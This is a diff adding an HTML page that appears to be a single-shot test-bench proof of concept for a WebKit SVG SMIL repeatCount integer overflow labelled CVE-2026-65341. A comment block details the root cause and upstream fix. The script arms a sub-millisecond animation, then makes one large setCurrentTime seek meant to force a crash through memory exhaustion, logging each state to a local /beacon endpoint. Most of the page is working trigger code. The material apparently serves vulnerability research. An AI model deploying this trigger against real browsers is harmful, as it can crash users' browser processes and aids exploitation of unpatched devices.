@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>B5 CVE-2026-65341 SVG SMIL repeatCount overflow single-shot</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;font-size:12px">
+<pre id="probe">B5 booting…</pre>
+<svg id="s1" width="16" height="16" viewBox="0 0 10 10" xmlns="http://www.w3.org/2000/svg">
+  <rect width="10" height="10" fill="red">
+    <animate attributeName="x" from="0" to="1" dur="0.0001s" repeatCount="indefinite" id="an1"/>
+  </rect>
+</svg>
+<script>
+// ============================================================================
+// B5 — CVE-2026-65341 SVG SMIL repeatCount IntegerOverflow [14.23 single-shot]
+//
+// prior art (grepped 2026-12-07):
+//   Upstream fix 28da9c5a83 (Safari 26.6.1, 2026-08-18, Bugzilla 318405):
+//     - calculateAnimationPercentAndRepeat(): repeat = static_cast<unsigned>(
+//       repeatingDuration/simpleDuration) had NO clamp; clampTo<unsigned> added
+//       (x86-64 double->unsigned OOR conversion is UNSPECIFIED — not saturating
+//       like AArch64 fcvtzu).
+//     - --repeat fired when fmod(rd, sd)==0; fmod(0,x)==0 -> 0-1 wraps UINT_MAX.
+//     - progress(): deleted the for (i=1..repeat) replay loop that appended
+//       m_pendingRepeatIterations + dispatchEventSoon per pass (allocation body).
+//   Trigger class: dur sub-ms + ONE setCurrentTime() discontinuous seek ->
+//   quotient ~4e9 narrowed into unsigned -> near-2^32 replay loop (alloc per
+//   pass) OR at minimum an unspecified-value repeat reaching other consumers.
+//   Apple impact line: "memory corruption"; analysis consensus: availability /
+//   controlled-crash primitive; no rw addrof/downstream index consumer known.
+//   p708 section D: SMIL census only (getCurrentTime) — NEVER sought timeline;
+//   setCurrentTime was never called on device. p648/p708 never indexed. B5
+//   first SMIL seek on this bench.
+//
+// Bench-law notes:
+//   - LLInt only (DFG/FTL OFF): no JIT confusion layer on top of this.
+//   - single-shot page, no timers, one seek; verdict from crash-timing:
+//     hard kill <=5s = progress-loop memory exhaustion path (65341 class);
+//     no kill = clean negative (clamp/fix present or quotient bounded).
+//   - Each pass keeps beacons minimal; BK posts every observable state BEFORE
+//     the seek so a WebProcess death leaves a readable last-beacon signature.
+// ============================================================================
+'use strict';
+var LOG = document.getElementById('probe');
+function bk(tag, d){
+  var s = String(d === undefined ? '' : d).slice(0, 150);
+  try{ fetch('/beacon/B5-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(), {keepalive:true}).catch(function(){}); }catch(e){}
+  try{ new Image().src='/beacon/B5i-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(); }catch(e){}
+  LOG.textContent += tag+' :: '+s+'\n';
+}
+function main(){
+  var svg = document.getElementById('s1');
+  var anim = document.getElementById('an1');
+  bk('BOOT','u=' + navigator.userAgent.slice(0,48));
+  bk('SMIL-0','anim present=' + (!!anim) + ' svg=' + (!!svg));
+  if (!svg || typeof svg.getCurrentTime !== 'function'){ bk('FATAL','no svg timeline API'); bk('DONE','aborted'); return; }
+  try{
+    var t0 = svg.getCurrentTime();
+    bk('SMIL-1','getCurrentTime() pre-seek = ' + t0.toFixed(6) + ' typeof=' + (typeof svg.setCurrentTime));
+    anim.beginElement();                       // arm the interval via SMIL API
+    bk('SMIL-2','beginElement() called, time=' + svg.getCurrentTime().toFixed(6));
+  }catch(e){ bk('SMIL-EXC','arm phase: ' + String(e).slice(0,80)); }
+  // ---- the CVE shape: ONE discontinuous seek -------------------------------
+  try{
+    svg.setCurrentTime(400000);               // ~4.6 days of timeline in one jump
+    bk('SEEK-DONE','setCurrentTime(400000) returned');
+  }catch(e){ bk('SEEK-EXC', String(e).slice(0,100)); }
+  try{
+    var t3 = svg.getCurrentTime();
+    bk('POST-SEEK','time now = ' + t3.toFixed(3));
+    bk('DONE','B5 complete — if no hard kill within seconds, 65341 = clean negative');
+  }catch(e){ bk('POST-EXC', String(e).slice(0,100)); bk('DONE','B5 ended in exception'); }
+}
+try{ main(); }catch(e){ bk('MAIN-EXC', String(e).slice(0,120)); bk('DONE','aborted in main'); }
+</script>
+</body>
+</html>
